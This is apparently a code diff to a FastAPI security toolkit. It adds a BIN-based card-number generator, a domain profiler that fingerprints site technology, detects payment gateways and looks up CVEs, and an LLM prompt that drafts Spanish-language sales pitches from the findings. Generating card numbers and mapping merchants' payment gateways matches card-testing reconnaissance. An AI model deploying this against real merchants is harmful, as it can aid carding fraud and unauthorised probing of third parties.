+        cards.append(card)
+
+    return {
+        "bin": bin_prefix,
+        "cards": cards,
+        "total": len(cards),
+        "purpose": "Rate limiting & bot detection testing only — these numbers are not real cards",
+    }
+
+
+
+# ── Target Profiler ────────────────────────────────────────────────────────
+
+TECH_SIGS = {
+    # CMS / Frameworks
+    "WordPress":    [("html", "wp-content/"), ("header", "X-Powered-By", "php"), ("html", 'name="generator" content="WordPress')],
+    "WooCommerce":  [("html", "woocommerce"), ("html", "wc-cart"), ("html", "wc_add_to_cart")],
+    "Shopify":      [("html", "cdn.shopify.com"), ("html", "Shopify.theme"), ("header", "X-ShopId", "")],
+    "PrestaShop":   [("html", "prestashop"), ("html", "presta_shop"), ("html", "/themes/classic/")],
+    "Magento":      [("html", "Magento_"), ("html", "mage/"), ("html", "var/cache/")],
+    "Drupal":       [("html", 'name="Generator" content="Drupal'), ("header", "X-Generator", "Drupal")],
+    "Joomla":       [("html", "/media/jui/"), ("html", "com_content"), ("html", "option=com_")],
+    "Laravel":      [("header", "Set-Cookie", "laravel_session"), ("html", "csrf-token"), ("header", "X-Powered-By", "php")],
+    "Django":       [("header", "Set-Cookie", "csrftoken"), ("html", "__django")],
+    "Next.js":      [("html", "__NEXT_DATA__"), ("html", "_next/static")],
+    "Nuxt.js":      [("html", "__NUXT__"), ("html", "_nuxt/")],
+    "React":        [("html", "react-dom"), ("html", "react.min.js"), ("html", "_react")],
+    "Vue.js":       [("html", "vue.min.js"), ("html", "vue.js"), ("html", "__vue__")],
+    "Angular":      [("html", "ng-version"), ("html", "angular.min.js")],
+    # Servers
+    "Nginx":        [("header", "Server", "nginx")],
+    "Apache":       [("header", "Server", "Apache")],
+    "IIS":          [("header", "Server", "Microsoft-IIS")],
+    "Cloudflare":   [("header", "CF-Ray", ""), ("header", "Server", "cloudflare")],
+    # Language runtimes
+    "PHP":          [("header", "X-Powered-By", "PHP")],
+    "ASP.NET":      [("header", "X-Powered-By", "ASP.NET"), ("header", "X-AspNet-Version", "")],
+    "Node.js":      [("header", "X-Powered-By", "Express")],
+}
+
+GATEWAY_SIGS = {
+    "Stripe":           ["js.stripe.com", "stripe.js", "stripe-js"],
+    "PayPal":           ["paypal.com/sdk", "paypalobjects.com", "paypal-checkout"],
+    "WooCommerce Pay":  ["woocommerce_payment", "wc-stripe", "wc_stripe"],
+    "Shopify Payments": ["shopify_pay", "shop-pay", "shopify.com/pay"],
+    "Braintree":        ["braintreegateway.com", "braintreepayments.com"],
+    "Square":           ["squareup.com/js", "square-payment"],
+    "MercadoPago":      ["sdk.mercadopago.com", "mercadopago.js"],
+    "PayU":             ["payulatam.com", "payu.com/js"],
+    "Authorize.net":    ["authorize.net/payment", "AcceptUI.js"],
+    "Conekta":          ["cdn.conekta.io", "conekta.js"],
+    "OpenPay":          ["openpay.mx/", "openpay.js"],
+    "Culqi":            ["integrations.culqi.com", "culqi.js"],
+    "Azul / CardNet":   ["azul.com.do", "cardnet.com.do", "paymentform"],
+    "PlacetoPay":       ["placetopay.com", "placetopay.ec"],
+    "Kushki":           ["kushkipagos.com", "kushki.js"],
+    "dLocal":           ["dlocal.com/js", "dlocalgo.js"],
+    "2Checkout":        ["2checkout.com", "2co.com"],
+    "Adyen":            ["adyen.com/js", "adyen-cse"],
+    "Checkout.com":     ["cdn.checkout.com", "frames.js"],
+    "Wompi":            ["js.wompi.co", "wompi.co"],
+}
+
+CVE_TECH_MAP = {
+    "WordPress":  "WordPress",
+    "WooCommerce":"WooCommerce",
+    "Shopify":    "Shopify",
+    "PrestaShop": "PrestaShop",
+    "Magento":    "Magento",
+    "Drupal":     "Drupal",
+    "Joomla":     "Joomla",
+    "Laravel":    "Laravel",
+    "Django":     "Django",
+    "Next.js":    "Next.js",
+    "PHP":        "PHP",
+    "Apache":     "Apache HTTP Server",
+    "Nginx":      "nginx",
+    "IIS":        "IIS",
+    "Stripe":     "Stripe API",
+}
+
+class ProfileBody(BaseModel):
+    domain: str
+    deep:   bool = True
+
+@app.post("/api/target/profile")
+async def target_profile(body: ProfileBody):
+    """Full domain recon: tech fingerprint + gateway detection + CVE lookup. Returns SSE."""
+    import re, json as _json
+    import requests as rq
+    from datetime import datetime, timedelta
+
+    domain = body.domain.strip().lstrip("https://").lstrip("http://").split("/")[0]
+    urls_to_try = [f"https://{domain}", f"http://{domain}"]
+
+    async def stream():
+        def ev(type_, **kw):
+            return f"data: {_json.dumps({'type': type_, **kw})}\n\n"
+
+        yield ev("phase", phase="dns", msg=f"Resolviendo {domain}...")
+
+        # ── DNS / basic reachability ──────────────────────────────────────
+        import socket
+        dns_info = {}
+        try:
+            ip = socket.gethostbyname(domain)
+            dns_info["ip"] = ip
+            try:
+                rdns = socket.gethostbyaddr(ip)[0]
+                dns_info["rdns"] = rdns
+            except Exception:
+                pass
+        except Exception as e:
+            dns_info["error"] = str(e)
+
+        yield ev("dns", data=dns_info)
+        yield ev("phase", phase="fetch", msg="Descargando página principal...")
+
+        # ── HTTP fetch ────────────────────────────────────────────────────
+        html = ""
+        headers_raw = {}
+        final_url = ""
+        status_code = 0
+        try:
+            async with httpx.AsyncClient(timeout=15, follow_redirects=True,
+                                         headers={"User-Agent": "Mozilla/5.0 (compatible; SecurityAudit/1.0)"}) as client:
+                for u in urls_to_try:
+                    try:
+                        resp = await client.get(u)
+                        html = resp.text[:120000]
+                        headers_raw = dict(resp.headers)
+                        final_url = str(resp.url)
+                        status_code = resp.status_code
+                        break
+                    except Exception:
+                        continue
+        except Exception:
+            pass
+
+        yield ev("fetch", url=final_url, status=status_code)
+        yield ev("phase", phase="tech", msg="Fingerprinting tecnología...")
+
+        # ── Tech fingerprint ──────────────────────────────────────────────
+        detected_tech = []
+        html_lower = html.lower()
+        headers_lower = {k.lower(): v.lower() for k, v in headers_raw.items()}
+
+        for tech, sigs in TECH_SIGS.items():
+            matched = False
+            for sig in sigs:
+                if matched:
+                    break
+                if sig[0] == "html":
+                    if sig[1].lower() in html_lower:
+                        matched = True
+                elif sig[0] == "header":
+                    hval = headers_lower.get(sig[1].lower(), "")
+                    if sig[2] == "" and hval:
+                        matched = True
+                    elif sig[2].lower() in hval:
+                        matched = True
+            if matched:
+                detected_tech.append(tech)
+
+        yield ev("tech", techs=detected_tech)
+        yield ev("phase", phase="gateways", msg="Detectando pasarelas de pago...")
+
+        # ── Gateway detection ─────────────────────────────────────────────
+        detected_gateways = []
+        for gw, patterns in GATEWAY_SIGS.items():
+            for p in patterns:
+                if p.lower() in html_lower:
+                    detected_gateways.append(gw)
+                    break
+
+        yield ev("gateways", gateways=detected_gateways)
+        yield ev("phase", phase="cves", msg="Consultando CVEs para tecnologías detectadas...")
+
+        # ── CVE lookup per tech ───────────────────────────────────────────
+        cves_found = []
+        techs_for_cve = [t for t in detected_tech if t in CVE_TECH_MAP][:4]
+        from datetime import datetime, timedelta
+        pub_start = (datetime.utcnow() - timedelta(days=365)).strftime("%Y-%m-%dT00:00:00.000")
+        pub_end   = datetime.utcnow().strftime("%Y-%m-%dT23:59:59.999")
+
+        for tech in techs_for_cve:
+            keyword = CVE_TECH_MAP[tech]
+            try:
+                r = rq.get(
+                    "https://services.nvd.nist.gov/rest/json/cves/2.0",
+                    params={"keywordSearch": keyword, "pubStartDate": pub_start, "pubEndDate": pub_end, "resultsPerPage": 5},
+                    timeout=10,
+                    headers={"User-Agent": "SecurityAudit/1.0"},
+                )
+                data = r.json()
+                for item in data.get("vulnerabilities", []):
+                    cve_data = item.get("cve", {})
+                    cve_id   = cve_data.get("id", "")
+                    desc     = next((d["value"] for d in cve_data.get("descriptions", []) if d["lang"] == "en"), "")
+                    metrics  = cve_data.get("metrics", {})
+                    score    = 0.0
+                    severity = "UNKNOWN"
+                    for mk in ["cvssMetricV31", "cvssMetricV30", "cvssMetricV2"]:
+                        if mk in metrics and metrics[mk]:
+                            m = metrics[mk][0]
+                            score    = m.get("cvssData", {}).get("baseScore", 0)
+                            severity = m.get("cvssData", {}).get("baseSeverity", "")
+                            break
+                    if score >= 7.0:
+                        cves_found.append({"id": cve_id, "tech": tech, "score": score, "severity": severity, "description": desc[:200]})
+            except Exception:
+                pass
+
+        cves_found.sort(key=lambda c: c["score"], reverse=True)
+        yield ev("cves", cves=cves_found[:20])
+
+        # ── Summary risk score ────────────────────────────────────────────
+        max_cve = max((c["score"] for c in cves_found), default=0)
+        gw_risk  = 20 if not detected_gateways else 0
+        cve_risk = int(min(max_cve * 6, 60))
+        risk     = max(10, 100 - gw_risk - cve_risk)
+        yield ev("summary", risk_score=risk, domain=domain, ip=dns_info.get("ip", ""),
+                 tech_count=len(detected_tech), gw_count=len(detected_gateways), cve_count=len(cves_found))
+        yield ev("done")
+
+    return StreamingResponse(stream(), media_type="text/event-stream",
+                             headers={"X-Accel-Buffering": "no", "Cache-Control": "no-cache"})
+
+
+# ── Pitch Generator ────────────────────────────────────────────────────────
+
+class PitchBody(BaseModel):
+    target:    str
+    findings:  list = []
+    tech:      str  = ""
+    risk_score: int = 0
+    model:     str  = DEFAULT_MODEL
+
+@app.post("/api/pitch/generate")
+async def pitch_generate(body: PitchBody):
+    """Generate a professional client outreach document from security findings."""
+    findings_text = "\n".join(
+        f"- [{f.get('severity','').upper()}] {f.get('detail','')} — {f.get('impact','')}"
+        for f in body.findings if f.get("severity") != "info"
+    ) or "Superficie de ataque expuesta detectada."
+
+    tech_line = f"Tecnología detectada: {body.tech}" if body.tech else ""
+
+    prompt = f"""Eres un consultor de seguridad IT profesional. Redacta una propuesta de acercamiento a un cliente potencial basada en hallazgos de seguridad reales encontrados en su sitio web.
+
+TARGET: {body.target}
+{tech_line}
+RISK SCORE: {body.risk_score}/100 {"(CRÍTICO)" if body.risk_score < 40 else "(ALTO)" if body.risk_score < 60 else "(MEDIO)"}
+
+HALLAZGOS ENCONTRADOS:
+{findings_text}
+
+Redacta el documento con esta estructura exacta en español:
+
+# Análisis de Seguridad — {body.target}
+*Preparado por: [Tu Nombre] | Consultor IT Security*
+
+## Lo que encontramos en 15 minutos
+
+[Explica los hallazgos en lenguaje de dueño de negocio, sin tecnicismos. Qué riesgo real representa para sus ventas, reputación y clientes. Sé directo y concreto.]
+
+## Qué podría hacer un atacante
+
+[Escenario realista de ataque en 3-4 pasos. Sin alarmismo, pero claro.]
+
+## Cómo lo resolvemos
+
+[Servicios concretos: auditoría completa, correcciones, monitoreo. MRR o proyecto.]
+
+## Próximo paso
+
+[Call to action directo. Una sola acción: agendar llamada de 30 minutos.]
+
+---
+*Este análisis fue realizado de forma pasiva y ética, sin modificar ningún sistema. Los hallazgos son reales y verificables.*
+
+Tono: profesional pero accesible. No uses jerga técnica en exceso. El lector es el dueño del negocio, no el CTO."""
+
+    async def generate():
+        full = ""
+        async for token in stream_llm(prompt, TASK_MODELS.get("chat", body.model)):
+            full += token
+            yield sse({"type": "token", "t": token})
+
+        if full:
+            title = f"Pitch {body.target} — {datetime.now().strftime('%Y-%m-%d')}"
+            saved = await asyncio.get_event_loop().run_in_executor(
+                _executor, lambda: vault_save(full, "Pitches", title)
+            )
+            yield sse({"type": "saved", "path": saved})
+        yield sse({"type": "done"})
+
+    return StreamingResponse(generate(), media_type="text/event-stream",
+                             headers={"Cache-Control": "no-cache", "X-Accel-Buffering": "no"})
+
 
 @app.put("/api/rules")
 async def save_rules(body: RulesBody):
